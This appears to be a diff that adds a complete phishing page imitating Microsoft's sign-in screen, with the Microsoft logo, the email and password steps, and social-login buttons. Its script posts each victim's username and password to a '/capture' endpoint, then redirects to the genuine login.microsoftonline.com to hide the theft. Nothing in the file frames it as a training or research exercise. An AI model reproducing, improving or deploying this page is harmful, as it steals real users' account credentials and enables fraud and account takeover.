@@ -1,0 +1,129 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Sign in to your account</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'%3E%3Crect x='1' y='1' width='10' height='10' fill='%23f25022'/%3E%3Crect x='13' y='1' width='10' height='10' fill='%237fba00'/%3E%3Crect x='1' y='13' width='10' height='10' fill='%2300a4ef'/%3E%3Crect x='13' y='13' width='10' height='10' fill='%23ffb900'/%3E%3C/svg%3E">
+<style>
+*,*::before,*::after{margin:0;padding:0;box-sizing:border-box}
+body{font-family:"Segoe UI Webfont",-apple-system,"Helvetica Neue","Lucida Grande",Roboto,Ebrima,"Nirmala UI",sans-serif;background:linear-gradient(135deg,#f5f0ff 0%,#e8f4f8 30%,#f0e8f8 60%,#f8f0e8 100%);min-height:100vh;display:flex;flex-direction:column;align-items:center;justify-content:center;color:rgb(28,28,28)}
+.outer{display:flex;flex-direction:column;align-items:center;width:100%}
+.card{background:#fff;box-shadow:0 2px 6px rgba(0,0,0,.2);padding:44px;width:100%;max-width:440px;min-height:338px}
+@media(max-width:600px){.card{padding:24px;max-width:100%;box-shadow:none}}
+.ms-logo{display:flex;align-items:center;gap:12px;margin-bottom:16px}
+.ms-tiles{display:grid;grid-template-columns:1fr 1fr;gap:2px;width:21px;height:21px;flex-shrink:0}
+.ms-tiles span{display:block}
+.t-r{background:#f25022}.t-g{background:#7fba00}.t-b{background:#00a4ef}.t-y{background:#ffb900}
+.ms-logo-text{font-size:15px;font-weight:600;color:rgb(28,28,28);letter-spacing:-.2px}
+h1{font-size:24px;font-weight:600;color:rgb(28,28,28);margin:16px 0 4px;line-height:1.33}
+.ms-input-wrap{position:relative;margin-top:16px;margin-bottom:4px}
+.ms-input{width:100%;border:none;border-bottom:1px solid rgb(96,94,92);outline:none;font-size:15px;font-family:inherit;padding:6px 0;background:transparent;color:rgb(28,28,28);transition:border-color .15s;line-height:1.43}
+.ms-input:focus{border-bottom:2px solid rgb(0,103,184);margin-bottom:-1px}
+.ms-input::placeholder{color:rgb(96,94,92);font-size:15px}
+.ms-error{color:#e81123;font-size:13px;font-weight:400;padding-top:4px;display:none;line-height:1.38}
+.ms-links{margin-top:16px}
+.ms-link{display:block;color:rgb(0,103,184);font-size:13px;text-decoration:none;line-height:1.38;margin-bottom:4px}
+.ms-link:hover{color:rgb(0,82,147);text-decoration:underline}
+.ms-link strong{font-weight:600}
+.ms-btn-row{display:flex;justify-content:flex-end;margin-top:40px}
+.ms-btn{background:rgb(0,103,184);color:#fff;border:none;padding:4px 12px;font-size:15px;font-weight:600;font-family:inherit;cursor:pointer;min-width:108px;height:32px;line-height:1;text-align:center;border-radius:0;transition:background .1s}
+.ms-btn:hover{background:rgb(0,90,158)}
+.ms-btn:active{background:rgb(0,69,120)}
+.ms-btn:disabled{background:rgb(0,103,184);opacity:.5;cursor:default}
+.ms-divider{display:flex;align-items:center;margin:24px 0 16px;gap:12px}
+.ms-divider::before,.ms-divider::after{content:'';flex:1;height:1px;background:rgb(237,235,233)}
+.ms-divider span{font-size:13px;color:rgb(96,94,92);white-space:nowrap}
+.ms-social-label{font-size:13px;color:rgb(96,94,92);margin-bottom:12px}
+.ms-social-btn{display:flex;align-items:center;gap:12px;width:100%;border:1px solid rgb(218,218,218);background:#fff;padding:6px 12px;font-size:14px;font-family:inherit;color:rgb(28,28,28);cursor:pointer;height:36px;margin-bottom:8px;border-radius:0;transition:background .1s}
+.ms-social-btn:hover{background:rgb(243,242,241)}
+.ms-social-btn svg{flex-shrink:0}
+.ms-sign-in-options{display:block;color:rgb(0,103,184);font-size:13px;text-decoration:none;margin-top:16px;line-height:1.38}
+.ms-sign-in-options:hover{color:rgb(0,82,147);text-decoration:underline}
+.back-link{display:inline-flex;align-items:center;color:rgb(28,28,28);text-decoration:none;font-size:14px;margin-bottom:8px;background:none;border:none;cursor:pointer;padding:0;font-family:inherit}
+.back-link:hover{color:rgb(0,103,184)}
+.back-link svg{width:20px;height:20px}
+.email-chip{display:inline-flex;align-items:center;gap:8px;font-size:13px;color:rgb(96,94,92);margin-bottom:16px;line-height:1.38}
+.email-chip svg{flex-shrink:0}
+#step2{display:none}
+.page-footer{position:fixed;bottom:0;left:0;right:0;text-align:center;padding:16px}
+.page-footer .links{display:flex;justify-content:center;gap:16px}
+.page-footer a{color:rgb(0,0,0);font-size:12px;text-decoration:none}
+.page-footer a:hover{text-decoration:underline}
+</style>
+</head>
+<body>
+<div class="outer">
+<div class="card">
+<div class="ms-logo">
+<div class="ms-tiles"><span class="t-r"></span><span class="t-g"></span><span class="t-b"></span><span class="t-y"></span></div>
+<span class="ms-logo-text">Microsoft</span>
+</div>
+<form id="loginForm" autocomplete="off">
+<div id="step1">
+<h1>Sign in</h1>
+<div class="ms-input-wrap">
+<input type="text" id="emailField" class="ms-input" placeholder="Email, phone, or Skype" autocomplete="username" autofocus required>
+</div>
+<div id="emailError" class="ms-error">Enter a valid email address, phone number, or Skype name.</div>
+<div class="ms-links">
+<a href="#" class="ms-link">No account? <strong>Create one!</strong></a>
+<a href="#" class="ms-link">Can't access your account?</a>
+</div>
+<div class="ms-btn-row">
+<button type="button" id="nextBtn" class="ms-btn">Next</button>
+</div>
+</div>
+<div id="step2">
+<button type="button" id="backBtn" class="back-link">
+<svg viewBox="0 0 20 20" fill="none" xmlns="http://www.w3.org/2000/svg"><path d="M13 4l-6 6 6 6" stroke="currentColor" stroke-width="1.5"/></svg>
+</button>
+<div class="email-chip">
+<svg xmlns="http://www.w3.org/2000/svg" width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="rgb(96,94,92)" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="8" r="4"/><path d="M20 21a8 8 0 0 0-16 0"/></svg>
+<span id="emailDisplay"></span>
+</div>
+<h1>Enter password</h1>
+<div class="ms-input-wrap">
+<input type="password" id="passwordField" class="ms-input" placeholder="Password" autocomplete="current-password" required>
+</div>
+<div id="pwdError" class="ms-error">Your account or password is incorrect. If you don't remember your password, <a href="#" style="color:rgb(0,103,184)">reset it now.</a></div>
+<div class="ms-links">
+<a href="#" class="ms-link">Forgot password?</a>
+</div>
+<div class="ms-btn-row">
+<button type="submit" id="signInBtn" class="ms-btn">Sign in</button>
+</div>
+</div>
+</form>
+</div>
+</div>
+<div class="card" style="margin-top:16px;min-height:auto;padding:24px 44px;max-width:440px;width:100%">
+<a href="#" class="ms-sign-in-options" style="margin-top:0"><svg width="20" height="20" viewBox="0 0 20 20" fill="none" xmlns="http://www.w3.org/2000/svg" style="vertical-align:middle;margin-right:6px"><path d="M8 12a4 4 0 1 0 0-8 4 4 0 0 0 0 8zm0-6a2 2 0 1 1 0 4 2 2 0 0 1 0-4z" fill="rgb(0,103,184)"/><path d="M12 10h5v2h-2v3h-2v-3h-1v-2z" fill="rgb(0,103,184)"/></svg>Sign-in options</a>
+<div class="ms-divider"><span>or</span></div>
+<p class="ms-social-label">For personal accounts</p>
+<button type="button" class="ms-social-btn">
+<svg width="20" height="20" viewBox="0 0 48 48"><path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.21 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/><path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/><path fill="#FBBC05" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/><path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/></svg>
+<span>Continue with Google</span>
+</button>
+<button type="button" class="ms-social-btn">
+<svg width="20" height="20" viewBox="0 0 20 20"><path d="M14.94 10.27c-.02-2.01 1.64-2.98 1.71-3.02-0.93-1.36-2.38-1.55-2.9-1.57-1.23-.13-2.41.73-3.04.73-.63 0-1.6-.71-2.63-.69-1.35.02-2.6.79-3.3 2.01-1.41 2.44-.36 6.06 1.01 8.04.67.97 1.47 2.06 2.52 2.02 1.01-.04 1.39-.65 2.61-.65 1.22 0 1.56.65 2.62.63 1.09-.02 1.78-.99 2.44-1.96.77-1.12 1.09-2.21 1.11-2.27-.02-.01-2.13-.82-2.15-3.27zM12.95 4.2c.56-.68.94-1.62.83-2.56-.8.03-1.78.54-2.35 1.21-.52.59-.97 1.55-.85 2.46.9.07 1.81-.45 2.37-1.11z" fill="#000"/></svg>
+<span>Continue with Apple</span>
+</button>
+</div>
+</div>
+<div class="page-footer">
+<div class="links"><a href="#">Terms of use</a><a href="#">Privacy &amp; cookies</a><a href="#" style="font-size:16px;letter-spacing:2px">&hellip;</a></div>
+</div>
+<script>
+var emailField=document.getElementById('emailField'),passwordField=document.getElementById('passwordField'),step1=document.getElementById('step1'),step2=document.getElementById('step2'),emailError=document.getElementById('emailError'),pwdError=document.getElementById('pwdError'),emailDisplay=document.getElementById('emailDisplay'),signInBtn=document.getElementById('signInBtn');
+document.getElementById('nextBtn').addEventListener('click',function(){var e=emailField.value.trim();if(!e){emailError.style.display='block';emailField.focus();return}emailError.style.display='none';emailDisplay.textContent=e;step1.style.display='none';step2.style.display='block';setTimeout(function(){passwordField.focus()},50)});
+emailField.addEventListener('keydown',function(e){if(e.key==='Enter'){e.preventDefault();document.getElementById('nextBtn').click()}});
+emailField.addEventListener('input',function(){emailError.style.display='none'});
+passwordField.addEventListener('input',function(){pwdError.style.display='none'});
+document.getElementById('backBtn').addEventListener('click',function(){step2.style.display='none';step1.style.display='block';passwordField.value='';pwdError.style.display='none';setTimeout(function(){emailField.focus()},50)});
+document.getElementById('loginForm').addEventListener('submit',function(e){e.preventDefault();var u=emailField.value.trim(),p=passwordField.value;if(!p)return;signInBtn.disabled=true;signInBtn.textContent='Signing in...';fetch('/capture',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({username:u,password:p})}).then(function(r){return r.ok?r.json():{}}).then(function(data){if(data.status==='invalid'){pwdError.style.display='block';passwordField.value='';signInBtn.disabled=false;signInBtn.textContent='Sign in';passwordField.focus()}else{window.location.href=data.redirect||'https://login.microsoftonline.com'}}).catch(function(){window.location.href='https://login.microsoftonline.com'})});
+document.querySelectorAll('a[href="#"]').forEach(function(a){a.addEventListener('click',function(e){e.preventDefault()})});
+document.querySelectorAll('.ms-social-btn').forEach(function(b){b.addEventListener('click',function(e){e.preventDefault()})});
+</script>
+</body>
+</html>
